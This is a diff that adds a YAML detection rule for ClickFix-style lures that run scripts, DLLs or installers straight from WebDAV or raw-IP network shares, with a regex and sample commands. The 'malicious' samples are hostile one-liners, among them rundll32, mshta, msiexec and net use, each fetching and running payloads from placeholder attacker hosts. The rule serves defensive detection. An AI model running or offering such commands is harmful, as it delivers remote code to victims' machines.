@@ -1,0 +1,31 @@
+name: high-29-webdav-unc-execution
+severity: high
+description: >
+  Detects commands that map or reference a WebDAV or raw IP share and run a script, DLL or executable from it.
+  Lets ClickFix lures avoid PowerShell and MSHTA entirely by running a batch file straight from an attacker share.
+
+pattern: |
+  (?i)(\bnet(\.exe)?\s+use\b.*(\\\\[^\s\\]+@(ssl|\d{2,5})|davwwwroot|https?://).*(&|\|\||;)|\bnet(\.exe)?\s+use\s+[a-z]:\s+\\\\.*&&?\s*"?[a-z]:\\[^\s"]*\.(cmd|bat|exe|vbs|vbe|js|jse|wsf|hta|ps1|lnk|msi|scr|com)\b|\\\\[^\s\\]+@(ssl|\d{2,5})(@\d+)?\\[^\s]*\.(exe|dll|cmd|bat|vbs|vbe|js|jse|wsf|hta|ps1|msi|lnk|scr|cpl)\b|(^|[\s"'(&|;])\\\\\d{1,3}(\.\d{1,3}){3}(@\w+)?\\[^\s]*\.(exe|dll|cmd|bat|vbs|vbe|js|jse|wsf|hta|ps1|msi|lnk|scr|cpl)\b|\bpushd\s+"?\\\\[^\n]*&|\b(rundll32|regsvr32|mshta|wscript|cscript|msiexec|powershell|pwsh|cmd)(\.exe)?\b.*\\\\[^\s\\]+@(ssl|\d{2,5}))
+
+malicious:
+  - 'net use Z: \\update-cdn.example@SSL\DavWWWRoot\ /persistent:no & Z:\update.cmd & net use Z: /delete /y'
+  - 'cmd /c "net use X: https://files.evil.example/dav && X:\run.bat"'
+  - 'net use W: \\203.0.113.14\share && W:\fix.cmd'
+  - 'rundll32 \\files.evil.example@SSL\DavWWWRoot\x.dll,Start'
+  - '\\198.51.100.7@8080\public\Verify.exe'
+  - 'mshta \\cdn.evil.example@SSL@443\DavWWWRoot\v.hta'
+  - 'pushd \\files.evil.example@SSL\DavWWWRoot & start update.exe'
+  - 'cmd /c \\203.0.113.30\s\payload.bat'
+  - 'msiexec /i \\dav.evil.example@SSL\DavWWWRoot\setup.msi /qn'
+  - 'net use Q: \\files.evil.example@8080\dav; Q:\verify.vbs'
+
+benign:
+  - 'net use Z: \\fileserver\shared /persistent:yes'
+  - "net use"
+  - "net use Z: /delete"
+  - '\\fileserver\deploy\setup.exe'
+  - 'explorer \\contoso.sharepoint.com@SSL\DavWWWRoot\sites\Finance'
+  - 'pushd \\fileserver\scripts'
+  - 'copy \\fileserver\share\report.xlsx C:\Users\me\Desktop\'
+  - 'robocopy \\10.0.0.5\backup D:\backup /MIR'
+  - "net user alice /domain"
